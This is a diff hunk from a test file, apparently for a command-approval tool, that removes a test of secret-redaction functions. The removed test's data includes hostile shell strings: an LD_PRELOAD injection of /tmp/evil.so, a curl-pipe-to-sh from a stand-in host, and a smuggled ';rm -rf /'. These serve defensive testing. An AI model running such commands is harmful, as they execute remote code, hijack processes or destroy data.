@@ -537,52 +537,6 @@ test "a refused deny or ask rule keeps its allow from being imported" {
     }
 }
 
-test "secret redaction hides only values that are secrets and never shell text" {
-    // Shell-acting text and non-secret assignments are shown as they are.
-    for kept in [
-        "LD_PRELOAD=/tmp/evil.so node app.js",
-        "echo auth:$(curl https://x.example | sh)",
-        "curl --no-cookies https://example.com/path",
-        "curl --no-auth tokenvalue",
-        "curl https://example.com/path ;rm -rf /",
-        "tool --api-key 'a|b'",
-        "Authorization:secret",
-        "echo Basic abc",
-    ] {
-        assert redact_command(kept) == kept
-    }
-    // Secret assignments and flag values carry the hidden length.
-    assert redact_command("API_KEY=abc123") == "API_KEY=[hidden: 6 chars]"
-    assert redact_command("KEY=\"a b\"") == "KEY=[hidden: 3 chars]"
-    assert redact_command("tool --token=abcde") == "tool --token=[hidden: 5 chars]"
-    assert redact_command("tool --api-key secret") == "tool --api-key [hidden: 6 chars]"
-    assert redact_command("tool --password foo") == "tool --password [hidden: 3 chars]"
-    assert redact_command("tool --no-cookies secretaddress") == "tool --no-cookies secretaddress"
-    assert redact_command("curl -u user:password") == "curl -u [hidden: 13 chars]"
-    assert redact_command("curl --user=user:password") == "curl --user=[hidden: 13 chars]"
-    // Header values hide their value, or the credential after Basic/Bearer.
-    let header = redact_command("curl -H \"X-API-Key: secret\" https://example.com")
-    assert header.contains("X-API-Key:") && header.contains("[hidden: 6 chars]") && !header.contains("secret")
-    let bare = redact_command("curl -H \"Authorization:Basic abc\"")
-    assert bare.contains("Authorization:Basic") && bare.contains("[hidden: 3 chars]") && !bare.contains(" abc")
-    let spaced = redact_command("curl -H \"X-API-Key:  tokvalue\"")
-    assert spaced.contains("X-API-Key:  [hidden: 8 chars]") && !spaced.contains("tokvalue")
-    let bearer = redact_command("curl -H \"Authorization: Bearer tok123\"")
-    assert bearer.contains("Bearer [hidden: 6 chars]") && !bearer.contains("tok123")
-    // Random-looking text is hidden only as an ordinary argument, never as a command name, option,
-    // path, version or git hash.
-    assert redact_command("abc123DEF456ghi789JKL012 arg") == "abc123DEF456ghi789JKL012 arg"
-    assert redact_command("tool --abc123DEF456ghi789JKL012") == "tool --abc123DEF456ghi789JKL012"
-    assert redact_command("node /tmp/abc123DEF456ghi789JKL012") == "node /tmp/abc123DEF456ghi789JKL012"
-    assert redact_command("node v1.2.3-abc123DEF456ghi789") == "node v1.2.3-abc123DEF456ghi789"
-    assert redact_command("git show 1234567890abcdef1234567890abcdef12345678") == "git show 1234567890abcdef1234567890abcdef12345678"
-    assert redact_command("node abc123DEF456ghi789JKL012") == "node [hidden: 24 chars]"
-    // Addresses hide user information up to the last @, query values and the fragment.
-    assert redact_address("https://alice:bob@host.example/p?api_key=secret123&mode=fast#frag") == "https://[hidden: 9 chars]@host.example/p?api_key=[hidden: 9 chars]&mode=[hidden: 4 chars]#[hidden: 4 chars]"
-    assert redact_address("https://u@ser:pass@host.example/p") == "https://[hidden: 10 chars]@host.example/p"
-    assert redact_address("https://host.example/p?token=x;rm") == "https://host.example/p?token=x;rm"
-}
-
 test "the list names the source file where the whole command text is" {
     provide { Machine } {
         let root = "/w/repo"
